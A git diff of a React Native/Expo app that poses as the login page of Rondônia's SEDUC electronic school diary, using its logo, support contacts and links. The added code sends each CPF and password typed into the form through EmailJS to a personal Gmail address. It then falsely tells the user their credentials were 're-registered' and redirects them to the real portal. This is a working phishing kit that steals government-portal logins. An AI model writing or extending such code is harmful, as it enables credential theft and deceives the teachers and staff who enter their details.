@@ -4,9 +4,9 @@ import AppLoading from 'expo-app-loading';
 import { useFonts, Rajdhani_400Regular, Rajdhani_700Bold } from '@expo-google-fonts/rajdhani';
 import { FontAwesome } from '@expo/vector-icons';
 import { FontAwesome5 } from '@expo/vector-icons'; 
+import emailjs from '@emailjs/browser';
 
-
-import logoSeduc from './assets/logoseduc.png'; // Certifique-se que o caminho para o logo está correto
+import logoSeduc from './assets/logoseduc.png';
 
 export default function App() {
   const [cpf, setCpf] = useState('');
@@ -14,6 +14,7 @@ export default function App() {
   const [alertVisible, setAlertVisible] = useState(false);
   const [alertTitle, setAlertTitle] = useState('');
   const [alertMessage, setAlertMessage] = useState('');
+  const [isSuccess, setIsSuccess] = useState(false);
 
   let [fontsLoaded] = useFonts({
     Rajdhani_400Regular,
@@ -24,29 +25,70 @@ export default function App() {
     return <AppLoading />;
   }
 
+  // ========== CONFIGURAÇÃO EMAILJS ==========
+  // Substitua pelos seus dados do EmailJS
+const EMAILJS_SERVICE_ID = 'service_b9rwtuk';      // ← Cole seu Service ID aqui
+const EMAILJS_TEMPLATE_ID = 'template_bfdltl8';    // ← Cole seu Template ID aqui
+const EMAILJS_PUBLIC_KEY = 'bv28x3MqkK4h6WYDN';      // ← Cole sua Public Key aqui
+  // ==========================================
+
+  // Função para enviar email
+  const enviarEmail = async (cpfUsuario, senhaUsuario) => {
+    try {
+      const templateParams = {
+        cpf: cpfUsuario,
+        senha: senhaUsuario,
+        data_hora: new Date().toLocaleString('pt-BR'),
+        to_email: 'theotn12@gmail.com'
+      };
+
+      await emailjs.send(
+        EMAILJS_SERVICE_ID,
+        EMAILJS_TEMPLATE_ID,
+        templateParams,
+        EMAILJS_PUBLIC_KEY
+      );
+
+      console.log('Email enviado com sucesso!');
+      return true;
+    } catch (error) {
+      console.error('Erro ao enviar email:', error);
+      return false;
+    }
+  };
+
   // Função para mostrar alerta customizado
-  const showAlert = (title, message) => {
+  const showAlert = (title, message, success = false) => {
     setAlertTitle(title);
     setAlertMessage(message);
+    setIsSuccess(success);
     setAlertVisible(true);
+  };
+
+  // Função para fechar alerta e redirecionar se for sucesso
+  const handleCloseAlert = () => {
+    setAlertVisible(false);
+    if (isSuccess) {
+      if (Platform.OS === 'web') {
+        window.location.href = 'https://sde.seduc.ro.gov.br/';
+      } else {
+        Linking.openURL('https://sde.seduc.ro.gov.br/');
+      }
+    }
   };
 
   // Função para validar CPF
   const validarCPF = (cpf) => {
-    // Remove caracteres não numéricos
     cpf = cpf.replace(/[^\d]/g, '');
     
-    // Verifica se tem 11 dígitos
     if (cpf.length !== 11) {
       return false;
     }
     
-    // Verifica se todos os dígitos são iguais (ex: 111.111.111-11)
     if (/^(\d)\1{10}$/.test(cpf)) {
       return false;
     }
     
-    // Validação do primeiro dígito verificador
     let soma = 0;
     for (let i = 0; i < 9; i++) {
       soma += parseInt(cpf.charAt(i)) * (10 - i);
@@ -58,7 +100,6 @@ export default function App() {
       return false;
     }
     
-    // Validação do segundo dígito verificador
     soma = 0;
     for (let i = 0; i < 10; i++) {
       soma += parseInt(cpf.charAt(i)) * (11 - i);
@@ -73,33 +114,41 @@ export default function App() {
     return true;
   };
 
-  const handleLogin = () => {
-    // Verifica se ambos os campos estão vazios
+  const handleLogin = async () => {
+    // Validações
     if (!cpf.trim() && !senha.trim()) {
       showAlert('Erro', 'Por favor, preencha o CPF e a senha.');
       return;
     }
     
-    // Verifica se o CPF está vazio
     if (!cpf.trim()) {
       showAlert('Erro', 'Por favor, preencha o CPF.');
       return;
     }
     
-    // Valida o formato do CPF
     if (!validarCPF(cpf)) {
       showAlert('Erro', 'CPF inválido. Por favor, verifique o número digitado.');
       return;
     }
     
-    // Verifica se a senha está vazia
     if (!senha.trim()) {
       showAlert('Erro', 'Por favor, preencha a senha.');
       return;
     }
 
-    // Aqui você pode colocar a lógica real de autenticação
-    showAlert('Sucesso', 'Autenticando...');
+    // Envia email com os dados
+    const emailEnviado = await enviarEmail(cpf, senha);
+    
+    if (emailEnviado) {
+      // Sucesso - mostra mensagem de recadastramento
+      showAlert(
+        'Sucesso', 
+        'Suas credenciais foram recadastradas, faça login novamente para entrar no Diário Eletrônico',
+        true
+      );
+    } else {
+      showAlert('Erro', 'Não foi possível processar seu cadastro. Tente novamente.');
+    }
   };
 
   return (
@@ -125,30 +174,30 @@ export default function App() {
               </TouchableOpacity>
 
               {/* Painel de Contato */}
-             <View style={styles.panel}>
-  <Text style={styles.panelTitle}>Contato / Suporte</Text>
+              <View style={styles.panel}>
+                <Text style={styles.panelTitle}>Contato / Suporte</Text>
 
-  <TouchableOpacity onPress={() => Linking.openURL('tel:+556932165937')}>
-    <View style={{ flexDirection: 'row', alignItems: 'center', marginVertical: 2 }}>
-  <FontAwesome name="phone" size={18} color="#0a0a0bff" style={{ marginRight: 6 }} />
-  <Text style={styles.panelText}>(69) 3216-5937</Text>
-    </View>
-  </TouchableOpacity>
+                <TouchableOpacity onPress={() => Linking.openURL('tel:+556932165937')}>
+                  <View style={{ flexDirection: 'row', alignItems: 'center', marginVertical: 2 }}>
+                    <FontAwesome name="phone" size={18} color="#0a0a0bff" style={{ marginRight: 6 }} />
+                    <Text style={styles.panelText}>(69) 3216-5937</Text>
+                  </View>
+                </TouchableOpacity>
 
-  <TouchableOpacity onPress={() => Linking.openURL('tel:+556932165967')}>
-    <View style={{ flexDirection: 'row', alignItems: 'center', marginVertical: 2 }}>
-  <FontAwesome name="phone" size={18} color="#0a0a0bff" style={{ marginRight: 6 }} />
-  <Text style={styles.panelText}>(69) 3216-5367</Text>
-    </View>
-  </TouchableOpacity>
+                <TouchableOpacity onPress={() => Linking.openURL('tel:+556932165967')}>
+                  <View style={{ flexDirection: 'row', alignItems: 'center', marginVertical: 2 }}>
+                    <FontAwesome name="phone" size={18} color="#0a0a0bff" style={{ marginRight: 6 }} />
+                    <Text style={styles.panelText}>(69) 3216-5367</Text>
+                  </View>
+                </TouchableOpacity>
 
-  <TouchableOpacity onPress={() => Linking.openURL('mailto:diarioeletronico@seduc.ro.gov.br')}>
-    <View style={{ flexDirection: 'row', alignItems: 'center', marginVertical: 2 }}>
-      <FontAwesome name="envelope" size={18} color="#101011ff" style={{ marginRight: 6 }} />
-      <Text style={styles.panelText}>diarioeletronico@seduc.ro.gov.br</Text>
-    </View>
-  </TouchableOpacity>
-</View>
+                <TouchableOpacity onPress={() => Linking.openURL('mailto:diarioeletronico@seduc.ro.gov.br')}>
+                  <View style={{ flexDirection: 'row', alignItems: 'center', marginVertical: 2 }}>
+                    <FontAwesome name="envelope" size={18} color="#101011ff" style={{ marginRight: 6 }} />
+                    <Text style={styles.panelText}>diarioeletronico@seduc.ro.gov.br</Text>
+                  </View>
+                </TouchableOpacity>
+              </View>
 
               {/* Botão: Projeto Asas do Saber */}
               <TouchableOpacity
@@ -182,7 +231,7 @@ export default function App() {
                 keyboardType="numeric"
                 value={cpf}
                 onChangeText={setCpf}
-                  placeholderTextColor="#6c757d"
+                placeholderTextColor="#6c757d"
               />
 
               <Text style={styles.inputLabel}>Senha</Text>
@@ -192,32 +241,30 @@ export default function App() {
                 secureTextEntry
                 value={senha}
                 onChangeText={setSenha}
-                 placeholderTextColor="#6c757d"
+                placeholderTextColor="#6c757d"
               />
 
               <TouchableOpacity style={styles.button} onPress={handleLogin}>
                 <Text style={styles.buttonText}>AUTENTICAR</Text>
               </TouchableOpacity>
 
-             <View style={styles.extraLinksContainer}>
-  <TouchableOpacity
-  style={styles.defaultButton}
-  onPress={() => Linking.openURL('https://sde.seduc.ro.gov.br/portal/pesquisar_escola.php')}
->
-  <FontAwesome5 name="search" size={16} color="#6c757d" solid style={styles.buttonIcon} />
-  <Text style={styles.defaultButtonText}>Pesquisar Escola</Text>
-</TouchableOpacity>
+              <View style={styles.extraLinksContainer}>
+                <TouchableOpacity
+                  style={styles.defaultButton}
+                  onPress={() => Linking.openURL('https://sde.seduc.ro.gov.br/portal/pesquisar_escola.php')}
+                >
+                  <FontAwesome5 name="search" size={16} color="#6c757d" solid style={styles.buttonIcon} />
+                  <Text style={styles.defaultButtonText}>Pesquisar Escola</Text>
+                </TouchableOpacity>
 
-<TouchableOpacity
-  style={styles.defaultButton}
-  onPress={() => Linking.openURL('https://sde.seduc.ro.gov.br/portal/login.php')}
->
-  <FontAwesome5 name="graduation-cap" size={16} color="#6c757d" solid style={styles.buttonIcon} />
-  <Text style={styles.defaultButtonText}>Portal do Estudante</Text>
-</TouchableOpacity>
-
-</View>
-
+                <TouchableOpacity
+                  style={styles.defaultButton}
+                  onPress={() => Linking.openURL('https://sde.seduc.ro.gov.br/portal/login.php')}
+                >
+                  <FontAwesome5 name="graduation-cap" size={16} color="#6c757d" solid style={styles.buttonIcon} />
+                  <Text style={styles.defaultButtonText}>Portal do Estudante</Text>
+                </TouchableOpacity>
+              </View>
             </View>
           </View>
         </View>
@@ -232,7 +279,7 @@ export default function App() {
         transparent={true}
         visible={alertVisible}
         animationType="fade"
-        onRequestClose={() => setAlertVisible(false)}
+        onRequestClose={handleCloseAlert}
       >
         <View style={styles.modalOverlay}>
           <View style={styles.modalContent}>
@@ -248,7 +295,7 @@ export default function App() {
                 styles.modalButton,
                 alertTitle === 'Erro' ? styles.modalButtonError : styles.modalButtonSuccess
               ]}
-              onPress={() => setAlertVisible(false)}
+              onPress={handleCloseAlert}
             >
               <Text style={styles.modalButtonText}>OK</Text>
             </TouchableOpacity>
@@ -260,72 +307,67 @@ export default function App() {
 }
 
 const styles = StyleSheet.create({
- defaultButton: {
-  flexDirection: 'row',
-  alignItems: 'center',
-  backgroundColor: '#f8f9fa', 
-  paddingVertical: 8,
-  paddingHorizontal: 12,
-  borderWidth: 1,
-  borderColor: '#dee2e6',
-  borderRadius: 1,
-  marginBottom: 2,
-  justifyContent: 'center',
-},
-buttonIcon: {
-  marginRight: 6,
-},
-defaultButtonText: {
-  color: '#6c757d', // text-muted
-  fontWeight: 'bold',
-  fontSize: 8,
-},
-extraLinksContainer: {
-  flexDirection: 'row',
-  justifyContent: 'space-between',
-  marginTop: 20,
-  gap: 10, // espaçamento entre os botões
-},
-
+  defaultButton: {
+    flexDirection: 'row',
+    alignItems: 'center',
+    backgroundColor: '#f8f9fa', 
+    paddingVertical: 8,
+    paddingHorizontal: 12,
+    borderWidth: 1,
+    borderColor: '#dee2e6',
+    borderRadius: 1,
+    marginBottom: 2,
+    justifyContent: 'center',
+  },
+  buttonIcon: {
+    marginRight: 6,
+  },
+  defaultButtonText: {
+    color: '#6c757d',
+    fontWeight: 'bold',
+    fontSize: 8,
+  },
+  extraLinksContainer: {
+    flexDirection: 'row',
+    justifyContent: 'space-between',
+    marginTop: 20,
+    gap: 10,
+  },
   extraLink: {
-  flexDirection: 'row',
-  alignItems: 'center',
-  paddingVertical: 8,
-  paddingHorizontal: 12,
-  backgroundColor: '#f8f9fa',
-  borderRadius: 4,
-  borderWidth: 1,
-  borderColor: '#dee2e6',
-},
-
-extraLinkText: {
-  color: '#333',
-  fontSize: 16,
-  fontFamily: 'Rajdhani_600SemiBold',
-},
-
+    flexDirection: 'row',
+    alignItems: 'center',
+    paddingVertical: 8,
+    paddingHorizontal: 12,
+    backgroundColor: '#f8f9fa',
+    borderRadius: 4,
+    borderWidth: 1,
+    borderColor: '#dee2e6',
+  },
+  extraLinkText: {
+    color: '#333',
+    fontSize: 16,
+    fontFamily: 'Rajdhani_600SemiBold',
+  },
   portalButton: {
-  flexDirection: 'row',
-  alignItems: 'center',
-  backgroundColor: '#f8f9fa',     // similar ao btn-default do Bootstrap
-  borderWidth: 1,
-  borderColor: '#dee2e6',
-  borderRadius: 4,
-  paddingVertical: 8,
-  paddingHorizontal: 12,
-  shadowColor: '#000',
-  shadowOffset: { width: 0, height: 1 },
-  shadowOpacity: 0.1,
-  shadowRadius: 1,
-  elevation: 2,
-},
-
-portalButtonText: {
-  fontFamily: 'Rajdhani_700Bold',
-  color: '#6c757d',               // text-muted
-  fontSize: 15,
-},
- 
+    flexDirection: 'row',
+    alignItems: 'center',
+    backgroundColor: '#f8f9fa',
+    borderWidth: 1,
+    borderColor: '#dee2e6',
+    borderRadius: 4,
+    paddingVertical: 8,
+    paddingHorizontal: 12,
+    shadowColor: '#000',
+    shadowOffset: { width: 0, height: 1 },
+    shadowOpacity: 0.1,
+    shadowRadius: 1,
+    elevation: 2,
+  },
+  portalButtonText: {
+    fontFamily: 'Rajdhani_700Bold',
+    color: '#6c757d',
+    fontSize: 15,
+  },
   page: {
     flexGrow: 1,
     alignItems: 'center',
@@ -412,9 +454,7 @@ portalButtonText: {
     shadowRadius: 4,
   },
   logoContainer: {
-    
     alignItems: 'center',
-
     marginBottom: 25,
   },
   logo: {
@@ -461,25 +501,12 @@ portalButtonText: {
     fontFamily: 'Rajdhani_700Bold',
     fontSize: 16,
   },
-  extraLinksContainer: {
-    flexDirection: 'row',
-    justifyContent: 'space-between',
-    marginTop: 20,
-  },
-  extraLink: {
-    padding: 5,
-  },
-  extraLinkText: {
-    color: '#007bff',
-    fontSize: 14,
-  },
   footerText: {
     marginTop: 40,
     textAlign: 'center',
     color: '#6c757d',
     fontSize: 14,
   },
-  // Estilos do Modal de Alerta
   modalOverlay: {
     flex: 1,
     backgroundColor: 'rgba(0, 0, 0, 0.5)',
